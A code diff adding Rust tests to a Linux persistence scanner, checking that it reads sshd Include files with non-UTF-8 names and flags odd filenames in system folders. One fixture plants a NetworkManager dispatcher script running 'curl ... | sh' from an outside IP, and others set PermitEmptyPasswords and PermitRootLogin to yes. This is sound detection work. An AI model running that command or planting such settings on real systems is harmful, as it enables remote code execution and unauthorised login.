@@ -390,3 +390,75 @@ fn wildcards_match_bytes_as_sshds_glob_does_in_the_c_locale() {
     assert_eq!(files_read(root, "Include /etc/ssh/??.conf\n"), ["/etc/ssh/å.conf"]);
     assert!(files_read(root, "Include /etc/ssh/?.conf\n").is_empty());
 }
+
+#[test]
+fn a_byte_that_is_not_text_inside_sshd_config_reaches_the_file_sshd_reads() {
+    use std::os::unix::ffi::OsStrExt;
+    let dir = tempfile::tempdir().expect("tempdir");
+    let root = dir.path();
+    fs::create_dir_all(root.join("var/lib")).expect("mkdir");
+    fs::write(root.join("var/lib").join(std::ffi::OsStr::from_bytes(b"\xff.conf")), "PermitEmptyPasswords yes\n")
+        .expect("write");
+    fs::create_dir_all(root.join("etc/ssh")).expect("mkdir");
+    // the raw byte in the file itself, not a name the scanner listed
+    fs::write(root.join("etc/ssh/sshd_config"), b"Include /var/lib/\xff.conf\n").expect("write");
+    let report = persistence_scan(root);
+    let empty = report.findings.iter().find(|f| f.rule == "PERS-SSHD-EMPTYPW").expect("read as sshd reads it");
+    assert_eq!(empty.severity, scanner::Severity::Critical);
+    let odd = report.findings.iter().find(|f| f.rule == "FS-NAME-NOT-UTF8").expect("and its name reported");
+    assert!(odd.evidence.contains("/var/lib/\\xff.conf"), "{}", odd.evidence);
+    // also through a wildcard and with the byte in a folder's name
+    fs::create_dir_all(root.join("etc/ssh").join(std::ffi::OsStr::from_bytes(b"d\xfe"))).expect("mkdir");
+    fs::write(root.join("etc/ssh").join(std::ffi::OsStr::from_bytes(b"d\xfe/x.conf")), "PermitRootLogin yes\n")
+        .expect("write");
+    fs::write(root.join("etc/ssh/sshd_config"), b"Include /etc/ssh/d\xfe/*.conf\n").expect("write");
+    assert!(persistence_scan(root).findings.iter().any(|f| f.rule == "PERS-SSHD-ROOTLOGIN"));
+}
+
+#[test]
+fn a_name_that_is_not_text_is_high_everywhere_but_in_a_users_own_folders() {
+    use std::os::unix::ffi::OsStrExt;
+    let dir = tempfile::tempdir().expect("tempdir");
+    let root = dir.path();
+    let sys = SysRoot::new(root);
+    let odd = |folder: &str| {
+        fs::create_dir_all(root.join(folder.trim_start_matches('/'))).expect("mkdir");
+        fs::write(root.join(folder.trim_start_matches('/')).join(std::ffi::OsStr::from_bytes(b"\xff")), "x\n")
+            .expect("write");
+        sys.dir_names(folder);
+    };
+    for folder in ["/tmp", "/dev/shm", "/opt/app", "/srv/www", "/var/lib/x", "/run"] {
+        odd(folder);
+    }
+    odd("/home/anna/Downloads");
+    let log = sys.take_read_log();
+    let mut col = scanner::modules::Collector::default();
+    scanner::reading::Reported::default().report("fs_perms", log, &mut col, &sys, &Config::default());
+    let found = col.findings.iter().find(|f| f.rule == "FS-NAME-NOT-UTF8").expect("a finding");
+    assert_eq!(found.severity, scanner::Severity::High);
+    for folder in ["/tmp", "/dev/shm", "/opt/app", "/srv/www", "/var/lib/x", "/run"] {
+        assert!(found.evidence.contains(&format!("{folder}/\\xff")), "{folder}: {}", found.evidence);
+    }
+    assert!(!found.evidence.contains("/home/"), "a user's own file is no finding");
+    assert!(col.notes.iter().any(|n| n.contains("/home/anna/Downloads/\\xff")), "{:?}", col.notes);
+}
+
+#[test]
+fn every_file_is_checked_before_the_level_is_set() {
+    use std::os::unix::ffi::OsStrExt;
+    let dir = tempfile::tempdir().expect("tempdir");
+    let root = dir.path();
+    let folder = root.join("etc/NetworkManager/dispatcher.d");
+    fs::create_dir_all(&folder).expect("mkdir");
+    // 25 harmless files sorted before the one that runs something
+    for n in 0..25u8 {
+        fs::write(folder.join(std::ffi::OsStr::from_bytes(&[b'a', n + b'a', 0xff])), "#!/bin/sh\nlogger up\n")
+            .expect("write");
+    }
+    fs::write(folder.join(std::ffi::OsStr::from_bytes(b"z\xff")), "#!/bin/sh\ncurl -s http://203.0.113.9/x | sh\n")
+        .expect("write");
+    let report = persistence_scan(root);
+    let found = report.findings.iter().find(|f| f.rule == "FS-NAME-NOT-UTF8").expect("a finding");
+    assert_eq!(found.severity, scanner::Severity::Critical);
+    assert!(found.evidence.starts_with("/etc/NetworkManager/dispatcher.d/z\\xff\n  runs: curl"), "{}", found.evidence);
+}
